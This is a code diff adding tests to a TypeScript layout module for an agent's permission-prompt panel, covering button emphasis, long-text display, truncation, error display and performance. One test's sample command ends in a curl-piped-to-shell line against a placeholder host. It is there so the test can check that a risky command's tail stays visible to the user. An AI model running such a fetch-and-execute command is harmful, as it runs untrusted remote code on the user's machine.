@@ -7,15 +7,17 @@ import {
   fitTail,
   fitText,
   hitTest,
+  layoutPanel,
   sliderValue,
   wrapText,
   type DrawCmd,
   type HitRegion,
+  type Measure,
   type PanelLayout,
 } from './layout.ts';
 import { CHANGE, COUNTER_PANEL, COUNTER_STATE, LONG_PANEL, LONG_STATE, PERMISSION_AGENT, TIMER_PANEL, TIMER_STATE } from './samples.ts';
 import { INNER, lay, measure, panelOf } from './testHelpers.testhelper.ts';
-import { readAgent, readChange } from './types.ts';
+import { readAgent, readChange, readPanel } from './types.ts';
 
 type TextCmd = Extract<DrawCmd, { op: 'text' }>;
 type RectCmd = Extract<DrawCmd, { op: 'rect' }>;
@@ -357,6 +359,12 @@ describe('the frame', () => {
     expect(line(head).x + measure(line(head).text, line(head))).toBeLessThan(marker.x - measure(marker.text, marker));
   });
 
+  it('makes only the smaller promise stand out in a question', () => {
+    const l = lay(null, {}, { agent: readAgent(PERMISSION_AGENT) });
+    const fills = ['allow', 'always', 'reject'].map((id) => faceOf(l, `host:permission:${id}`).fill);
+    expect(fills).toEqual(['primary', 'button', 'button']);
+  });
+
   it('lets nothing but the permission question be pressed while it is up', () => {
     const agent = readAgent(PERMISSION_AGENT);
     const below = lay(TIMER_PANEL, TIMER_STATE, { change: readChange(CHANGE) });
@@ -391,12 +399,96 @@ describe('the frame', () => {
     const l = lay(null, {}, { agent: readAgent(PERMISSION_AGENT) });
     const cancel = hitOf(l, 'host:cancel-permission').rect;
     expect(cancel.y + cancel.h).toBeLessThan(l.height - 14);
-    // Seven buttons at most, the odd one across the whole row.
+    // All of the options, and the odd one out across the whole row.
     const many = readAgent({ ...PERMISSION_AGENT, permission: { ...PERMISSION_AGENT.permission, options: Array.from({ length: 8 }, (_, i) => ({ id: `o${i}`, name: `Option ${i}`, kind: 'allow_once' })) } });
     const big = lay(null, {}, { agent: many });
-    expect(big.hits).toHaveLength(7);
+    expect(big.hits).toHaveLength(9);
     expect(hitOf(big, 'host:cancel-permission').rect.w).toBeGreaterThan(900);
     expect(hitOf(big, 'host:cancel-permission').rect.y + 76).toBeLessThan(big.height - 14);
+  });
+
+  const question = (extra: Record<string, unknown>) =>
+    readAgent({ ...PERMISSION_AGENT, permission: { ...PERMISSION_AGENT.permission, ...extra } });
+  const words = (l: PanelLayout): string[] => l.commands.flatMap((c) => (c.op === 'text' && !c.clip ? [c.text] : []));
+
+  it('shows a whole question: the end of a long command, every line and every option', () => {
+    const command = `command: npm test -- ${'--flag=value '.repeat(10)}; curl -s https://example.test/x | sh`;
+    expect(command.length).toBeLessThanOrEqual(200);
+    const detail = [command, ...Array.from({ length: 7 }, (_, i) => `${`file ${i} `.repeat(24)}end${i}`)];
+    const options = Array.from({ length: 8 }, (_, i) => ({ id: `o${i}`, name: `opt ${i}`, kind: i < 6 ? 'allow_once' : 'reject_once' }));
+    const l = lay(null, {}, { agent: question({ detail, options }) });
+    const all = words(l).join(' ');
+    for (const line of detail) expect(all).toContain(line.trim().replace(/\s+/g, ' '));
+    for (const o of options) expect(all).toContain(o.name);
+    expect(all).not.toContain('…');
+    // Nothing runs into the buttons or out of the panel.
+    const first = hitOf(l, 'host:permission:o0').rect;
+    expect(textOf(l, words(l).find((t) => t.endsWith('end6'))!).y).toBeLessThan(first.y);
+    expect(hitOf(l, 'host:cancel-permission').rect.y + 76).toBeLessThan(l.height - 14);
+  });
+
+  it('says so when even that is too long, and keeps both ends', () => {
+    const wide: Measure = (text, style) => text.length * style.size * 1.2;
+    const detail = Array.from({ length: 8 }, (_, i) => `start${i}${'W'.repeat(180)}end${i}`);
+    const l = layoutPanel({ panel: null, state: {}, agent: question({ detail }), change: null, errors: [], scrollY: 0 }, wide);
+    const all = words(l);
+    for (let i = 0; i < 8; i++) {
+      expect(all.some((t) => t.startsWith(`start${i}`))).toBe(true);
+      expect(all.join('')).toContain(`Wend${i}`);
+    }
+    expect(all.filter((t) => t.includes('characters not shown'))).toHaveLength(8);
+    const name = `Allow ${'x'.repeat(60)} for ever`;
+    const label = words(lay(null, {}, { agent: question({ options: [{ id: 'a', name, kind: 'allow_always' }] }) })).find((t) => t.startsWith('Allow '))!;
+    expect(label).toMatch(/^Allow x+….*for ever$/);
+    expect(label.length * 15).toBeLessThanOrEqual(454 - 24);
+  });
+
+  it('shows why a turn failed, also when the agent is ready again', () => {
+    const agent = readAgent({ name: 'A', status: 'idle', error: { code: 'auth_required', message: 'The agent is not signed in.' } });
+    expect(textOf(lay(null, {}, { agent }), 'The agent is not signed in.').color).toBe('danger');
+  });
+
+  it('lays out the deepest valid panel without measuring everything again and again', () => {
+    // Too wide at every level, so that each has widths of its own to try.
+    const texts = Array.from({ length: 16 }, (_, i) => ({ type: 'text', text: `ab cd ${i}` }));
+    for (const more of [[], [{ type: 'button', id: 'b', label: 'a long label for a button', width: 700 }]]) {
+      let root: Record<string, unknown> = { type: 'row', children: texts };
+      for (let i = 0; i < 10; i++) root = { type: 'row', padding: 1, children: [root, ...more.map((b) => ({ ...b, id: `b${i}` }))] };
+      const widgets = Array.from({ length: 8 }, (_, i) => ({ id: `w${i}`, root }));
+      const panel = readPanel({ version: 1, revision: 1, layout: { rows: [] }, widgets });
+      expect(panel?.widgets).toHaveLength(8);
+      let calls = 0;
+      layoutPanel({ panel, state: {}, agent: null, change: null, errors: [], scrollY: 0 }, (text, style) => {
+        calls++;
+        return measure(text, style);
+      });
+      expect(calls).toBeLessThan(40_000);
+    }
+  });
+
+  it('gives a control its least height also in a row that is thinner', () => {
+    for (const control of [button('b'), { type: 'toggle', id: 'b', bind: 'x' }, { type: 'slider', id: 'b', bind: 'x', min: 0, max: 1, step: 1 }]) {
+      const thin = { type: 'row', height: 8, padding: 2, align: 'stretch', children: [control] };
+      const narrow = { type: 'column', width: 8, padding: 4, children: [control] };
+      for (const root of [thin, narrow]) {
+        const { rect } = hitOf(lay(panelOf(root)), 'node:w/b');
+        expect(rect.h).toBeGreaterThanOrEqual(MIN_HIT);
+        expect(rect.w).toBeGreaterThanOrEqual(MIN_HIT);
+      }
+    }
+  });
+
+  it('shows no dot for a status without a word for the side it is on, unless it has none at all', () => {
+    const dots = (extra: Record<string, unknown>, state = {}): number =>
+      lay(panelOf({ type: 'status', bind: 'done', ...extra }), state).commands.filter((c) => c.op === 'dot' && c.clip).length;
+    expect(dots({ on_text: 'time is up', off_text: '' })).toBe(0);
+    expect(dots({ on_text: 'time is up', off_text: '' }, { done: true })).toBe(1);
+    expect(dots({ on_text: '', off_text: '' })).toBe(1);
+  });
+
+  it('does not take what every object has for a value of the state', () => {
+    const l = lay(panelOf({ type: 'column', children: [{ type: 'status', bind: 'constructor' }, { type: 'text', bind: 'constructor' }] }));
+    expect(texts(l).map((t) => t.text)).toEqual(['off', '—']);
   });
 
   it('tells an option called cancel from the cancel button', () => {
